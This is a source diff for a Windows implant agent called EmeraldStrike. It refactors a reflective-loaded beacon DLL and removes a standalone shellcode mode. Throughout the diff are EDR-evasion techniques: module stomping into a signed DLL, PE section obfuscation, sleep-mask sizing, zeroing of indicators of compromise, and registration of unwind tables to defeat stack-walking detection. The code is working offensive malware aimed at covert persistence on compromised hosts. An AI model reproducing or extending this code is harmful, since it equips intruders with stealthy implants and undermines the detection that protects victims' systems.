@@ -89,22 +89,16 @@ extern "C" void ___chkstk_ms(void) {
 }
 #endif
 
-#ifdef DLL_MODE
-// DLL mode: static INSTANCE with standard global access (no PIC ASM needed)
+// DLL mode: static INSTANCE with standard global access
 static INSTANCE g_DllInstance;
 static BOOL g_DllInitialized = FALSE;
-
-EXTERN_C ULONG __Instance_offset = 0;
-EXTERN_C PVOID __Instance = NULL;
 
 EXTERN_C PVOID _get_instance(VOID) {
     return (PVOID)&g_DllInstance;
 }
 
-// Force .reloc section - UDRL loader crashes without it
+// Force .reloc section - reflective loaders crash without it
 EXTERN_C __attribute__((used)) PVOID _es_reloc_anchor = (PVOID)&_get_instance;
-
-#endif
 
 int es_strlen(const char* s) {
     int n = 0;
@@ -761,6 +755,20 @@ static VOID obfuscate_pe_sections(PINSTANCE inst, PVOID dll_base) {
 
 VOID agent_init(PINSTANCE inst, HINSTANCE hDll) {
     SALT_RETAIN(inst);   // build-randomisation sink: keeps the per-build salt alive
+
+    // Base describes the mapped agent image. The reflective bootstrap (or a
+    // UDRL) hands us the mapped DLL base in hDll; SizeOfImage comes from the
+    // PE headers. Sleep mask region sizing and stomp helpers read Base.
+    // (The flat-PIC __InstanceStorage math is retired with the blob mode.)
+    if (hDll) {
+        PIMAGE_DOS_HEADER dos = (PIMAGE_DOS_HEADER)(PVOID)hDll;
+        if (dos->e_magic == 0x5A4D) {
+            PIMAGE_NT_HEADERS nt = (PIMAGE_NT_HEADERS)((PBYTE)hDll + dos->e_lfanew);
+            inst->Base.Buffer = (PVOID)hDll;
+            inst->Base.Length = (ULONG)nt->OptionalHeader.SizeOfImage;
+        }
+    }
+
 #if defined(INJECTION_TECHNIQUE) && INJECTION_TECHNIQUE == 5 /* INJECT_CASCADE */
     // Kill the shim-callback re-invocation window before anything can free
     // the payload allocation (see cascade_sanitize_shims comment). Declared
@@ -1415,38 +1423,6 @@ VOID es_smb_process_tasking(PINSTANCE inst, const BYTE* msg, DWORD msg_len,
 VOID agent_main(PINSTANCE inst) {
     inst->Running = TRUE;
 
-    // In module-stomped mode, TRACE may crash because CreateFileA is resolved
-    // but the inst passed here is in the sacrifice DLL's .text.
-    // Let's verify the APIs are valid before using them.
-#ifdef INCLUDE_EVASION_MODULE_STOMP
-#ifdef _WIN64
-    if (inst->ModuleStomp.bEntryPatched && inst->pOriginalAlloc && inst->szOriginalAlloc) {
-        // Directly call VirtualProtect via function pointer - don't go through
-        // gate_ wrapper or TRACE (both might access structures that are invalid
-        // in the new copy).
-        DWORD _mso = 0;
-        if (inst->Win32.VirtualProtect) {
-            inst->Win32.VirtualProtect(inst->pOriginalAlloc,
-                inst->szOriginalAlloc, PAGE_READWRITE, &_mso);
-        }
-        es_memset(inst->pOriginalAlloc, 0, inst->szOriginalAlloc);
-#if !defined(INJECTION_TECHNIQUE) || INJECTION_TECHNIQUE != 5 /* not cascade */
-        // Cascade builds keep this allocation reserved: a pending APC queued
-        // before the shim sanitizer ran still points here, and freeing lets
-        // the loader recycle the pages - a late APC then AVs executing api-set
-        // name strings (dump-verified rundll32.exe.7636.dmp). Zeroing kills
-        // the Modified-Code IoC; the anonymous RW region stays mapped and a
-        // stray re-entry faults on zeroed non-code instead of live strings.
-        if (inst->Win32.VirtualFree) {
-            inst->Win32.VirtualFree(inst->pOriginalAlloc, 0, MEM_RELEASE);
-        }
-#endif
-        inst->pOriginalAlloc = NULL;
-        inst->szOriginalAlloc = 0;
-    }
-#endif
-#endif
-
     TRACE(inst, "agent_main: entered");
     DBG(inst, "[ES] agent_main entered");
 
@@ -1941,26 +1917,18 @@ VOID agent_main(PINSTANCE inst) {
 }
 
 // DllMain - handles UDRL protocol: DLL_BEACON_USER_DATA → DLL_PROCESS_ATTACH → DLL_BEACON_START
-#ifdef DLL_MODE
 static DWORD WINAPI _agent_thread(LPVOID param) {
     agent_main((PINSTANCE)param);
     return 0;
 }
 
 extern "C"
-#else
-__attribute__((section(".text$A")))
-#endif
 BOOL WINAPI DllMain(HINSTANCE hDll, DWORD dwReason, LPVOID lpReserved) {
-#ifdef DLL_MODE
     PINSTANCE inst = &g_DllInstance;
     if (!g_DllInitialized) {
         es_memset(inst, 0, sizeof(INSTANCE));
         g_DllInitialized = TRUE;
     }
-#else
-    PINSTANCE inst = EMERALDSTRIKE_INSTANCE;
-#endif
 
     switch (dwReason) {
         case DLL_BEACON_USER_DATA:
@@ -1978,11 +1946,9 @@ BOOL WINAPI DllMain(HINSTANCE hDll, DWORD dwReason, LPVOID lpReserved) {
         case DLL_PROCESS_ATTACH:
             agent_init(inst, hDll);
             DBG(inst, "[ES] DLL_PROCESS_ATTACH done");
-#ifdef DLL_MODE
             if (!inst->pUserData) {
                 gate_CreateThread(inst, NULL, 0, (LPTHREAD_START_ROUTINE)_agent_thread, inst, 0, NULL);
             }
-#endif
             break;
 
         case DLL_BEACON_START:
@@ -1992,104 +1958,3 @@ BOOL WINAPI DllMain(HINSTANCE hDll, DWORD dwReason, LPVOID lpReserved) {
     }
     return TRUE;
 }
-
-#ifndef DLL_MODE
-// C entry point called from ASM - for standalone PIC mode (no UDRL)
-EXTERN_C VOID main_entry(PVOID base_addr) {
-    PINSTANCE inst = EMERALDSTRIKE_INSTANCE;
-    es_memset(inst, 0, sizeof(INSTANCE));
-    inst->Base.Buffer = base_addr;
-    // resolve_apis is inside agent_init - call resolve_apis first so the trace
-    // helper has its API pointers, then trace.
-    resolve_apis(inst);
-
-    // Compute Base.Length: total shellcode size from _start through __InstanceStorage.
-    // __InstanceStorage (16384 bytes) is at the end of the .text blob.
-    // INSTANCE pointer from _get_instance() points into __InstanceStorage.
-    // Total length = (INSTANCE address + sizeof(INSTANCE) padding) - base_addr.
-    // More precisely: __InstanceStorage is INSTANCE_STORAGE_SIZE bytes, and the
-    // INSTANCE lives at the start of it. Total blob =
-    // (PBYTE)inst + INSTANCE_STORAGE_SIZE - (PBYTE)base_addr.
-    inst->Base.Length = (ULONG)((PBYTE)inst + INSTANCE_STORAGE_SIZE - (PBYTE)base_addr);
-
-    // ── Register the blob's unwind data (RtlAddFunctionTable) ──
-    // The flat blob has no PE headers, so the loader never sees an exception
-    // directory and every stack walk (EDR stack walking, RtlCaptureStackBackTrace,
-    // exception dispatch) stops at the first agent frame. entry.x64.asm stores
-    // the .pdata link VMAs in .instdata next to __Instance; runtime address =
-    // base_addr + link VMA (the blob is copied verbatim, so link RVAs == offsets).
-    {
-        // .instdata layout (entry.x64.asm): [PdataStartPtr dq][PdataEndPtr dq]
-        // [__Instance_offset dd][pad 4][__Instance dq][16KB storage]
-        // inst = storage start -> PdataEndPtr at inst-20, PdataStartPtr at inst-28.
-        PVOID* pPdataStart = (PVOID*)((PBYTE)inst - 28);
-        PVOID* pPdataEnd   = (PVOID*)((PBYTE)inst - 20);
-        ULONG_PTR linkStart = (ULONG_PTR)*pPdataStart;
-        ULONG_PTR linkEnd   = (ULONG_PTR)*pPdataEnd;
-        if (linkStart && linkEnd > linkStart && linkEnd < 0x08000000ULL &&
-            (linkEnd - linkStart) % 12 == 0) {
-            typedef BOOLEAN (WINAPI *fnRtlAddFunctionTable_t)(PVOID, DWORD, ULONG64);
-            xstr(_raft2, "RtlAddFunctionTable");
-            fnRtlAddFunctionTable_t pAddFT = (fnRtlAddFunctionTable_t)(void*)resolve_function(
-                inst->Modules.Ntdll, hash_string_djb2(_raft2));
-            if (pAddFT) {
-                // The unwinder binary-searches the table - it MUST be sorted by
-                // BeginAddress. Link order is not address order (e.g. the _start
-                // stub lands in .text$B after .text$A), so sort in place first
-                // (insertion sort; a few hundred entries, runs once).
-                PRUNTIME_FUNCTION rf = (PRUNTIME_FUNCTION)((PBYTE)base_addr + linkStart);
-                DWORD rfCount = (DWORD)((linkEnd - linkStart) / 12);
-                for (DWORD i = 1; i < rfCount; i++) {
-                    RUNTIME_FUNCTION key = rf[i];
-                    DWORD j = i;
-                    while (j > 0 && rf[j - 1].BeginAddress > key.BeginAddress) {
-                        rf[j] = rf[j - 1];
-                        j--;
-                    }
-                    rf[j] = key;
-                }
-                inst->dwUnwindRegResult =
-                    pAddFT((PVOID)((PBYTE)base_addr + linkStart),
-                           rfCount,
-                           (ULONG64)(UINT_PTR)base_addr) ? 2 : 3;
-            } else {
-                inst->dwUnwindRegResult = 4;
-            }
-        } else {
-            inst->dwUnwindRegResult = 5;  // sanity fail
-        }
-    }
-
-    agent_init(inst, (HINSTANCE)base_addr);
-
-#ifdef INCLUDE_EVASION_MODULE_STOMP
-#ifdef _WIN64
-    // Module stomping: copy the agent into a signed DLL's .text section.
-    // Must run after agent_init (needs resolved APIs, parsed config, evasion patches).
-    // If successful, module_stomp_init transfers execution to the stomped copy's
-    // agent_main and does NOT return. If it fails, we fall through to agent_main
-    // from the original allocation.
-    if (inst->Base.Length > 0 && !inst->ModuleStomp.bEntryPatched) {
-        if (module_stomp_init(inst)) {
-            // Execution was transferred; we should not reach here.
-            // But if we do (e.g. agent_main returned), just exit.
-            TRACE(inst, "main_entry: module_stomp_init returned TRUE (transfer)");
-            return;
-        }
-        TRACE(inst, "main_entry: module_stomp_init returned FALSE");
-        DBG(inst, "[ES] ModuleStomp failed, continuing from original allocation");
-    }
-#endif
-#endif
-
-    /* NOTE: INCLUDE_EVASION_CLEANUP does not apply here. In standalone PIC mode
-       base_addr is the allocation holding this agent's own .text and instance
-       storage (the linker script merges everything into one .text that the
-       builder dumps as shellcode). discover_shellcode_alloc/cleanup_shellcode
-       would VirtualProtect it PAGE_READWRITE, zero and free it while we are
-       still executing inside it - instant AV on the next instruction fetch. */
-
-    agent_main(inst);
-    TRACE(inst, "main_entry: agent_main returned");
-}
-#endif
